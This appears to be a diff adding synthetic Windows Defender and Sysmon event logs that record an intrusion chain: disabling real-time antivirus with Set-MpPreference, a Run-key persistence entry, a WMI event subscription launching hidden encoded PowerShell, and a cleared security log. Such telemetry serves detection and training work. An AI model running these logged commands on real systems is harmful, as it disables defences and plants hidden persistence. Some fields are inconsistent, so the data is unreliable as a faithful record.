@@ -1,0 +1,585 @@
+{
+  "Events": [
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Windows Defender",
+            "@Guid": "{11cd958a-c507-4ef3-b3f2-5fd9dfbd42b9}"
+          },
+          "EventID": 5001,
+          "Version": 0,
+          "Level": 4,
+          "Task": 0,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:52:11.660Z"
+          },
+          "EventRecordID": 4129,
+          "Channel": "Microsoft-Windows-Windows Defender/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "Product Name",
+              "#text": "Microsoft Defender Antivirus"
+            },
+            {
+              "@Name": "Product Version",
+              "#text": "4.18.23110.3"
+            },
+            {
+              "@Name": "Real-Time Protection",
+              "#text": "DISABLED"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 13,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:53:02.441Z"
+          },
+          "EventRecordID": 4130,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "SetValue"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:53:02.441"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6101"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "TargetObject",
+              "#text": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring"
+            },
+            {
+              "@Name": "Details",
+              "#text": "DWORD (0x00000000)"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:53:40.227Z"
+          },
+          "EventRecordID": 4131,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:53:40.227"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6124-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6124"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "powershell.exe -Command Set-MpPreference -DisableRealtimeMonitoring $true"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6125-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6125"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "\"cmd.exe\" /c powershell -Command Set-MpPreference -DisableRealtimeMonitoring $true"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 13,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:54:15.883Z"
+          },
+          "EventRecordID": 4132,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "SetValue"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:54:15.883"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6101"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "TargetObject",
+              "#text": "HKU\\S-1-5-21-8842-1104-1104\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater"
+            },
+            {
+              "@Name": "Details",
+              "#text": "C:\\Users\\a.hassan\\AppData\\Roaming\\Updater\\updater.exe"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 13,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:54:52.010Z"
+          },
+          "EventRecordID": 4133,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "SetValue"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:54:52.010"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6101"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "TargetObject",
+              "#text": "HKU\\S-1-5-21-8842-1104-1104\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders"
+            },
+            {
+              "@Name": "Details",
+              "#text": "C:\\Users\\a.hassan\\Documents"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 19,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:55:00.118Z"
+          },
+          "EventRecordID": 4134,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "WmiFilter"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:55:00.118"
+            },
+            {
+              "@Name": "Operation",
+              "#text": "Created"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "EventNamespace",
+              "#text": "root\\cimv2"
+            },
+            {
+              "@Name": "Name",
+              "#text": "Updater"
+            },
+            {
+              "@Name": "Query",
+              "#text": "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 20,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:55:01.004Z"
+          },
+          "EventRecordID": 4135,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "WmiConsumer"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:55:01.004"
+            },
+            {
+              "@Name": "Operation",
+              "#text": "Created"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "Name",
+              "#text": "Updater"
+            },
+            {
+              "@Name": "Type",
+              "#text": "Command Line"
+            },
+            {
+              "@Name": "Destination",
+              "#text": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 21,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:55:02.557Z"
+          },
+          "EventRecordID": 4136,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "EventType",
+              "#text": "WmiBinding"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:55:02.557"
+            },
+            {
+              "@Name": "Operation",
+              "#text": "Created"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "Consumer",
+              "#text": "CommandLineEventConsumer.Name=\"Updater\""
+            },
+            {
+              "@Name": "Filter",
+              "#text": "EventFilter.Name=\"Updater\""
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Security-Auditing",
+            "@Guid": "{54849625-5478-4994-a5ba-3e3b0328c30d}"
+          },
+          "EventID": 1102,
+          "Version": 2,
+          "Level": 4,
+          "Task": 104,
+          "Opcode": 0,
+          "Keywords": "0x8020000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:58:44.332Z"
+          },
+          "EventRecordID": 4137,
+          "Channel": "Security",
+          "Computer": "DC-01",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "SubjectUserSid",
+              "#text": "S-1-5-21-8842-1104-1104"
+            },
+            {
+              "@Name": "SubjectUserName",
+              "#text": "administrator"
+            },
+            {
+              "@Name": "SubjectDomainName",
+              "#text": "CORP"
+            },
+            {
+              "@Name": "SubjectLogonId",
+              "#text": "0x8c31f2"
+            }
+          ]
+        }
+      }
+    }
+  ]
+}
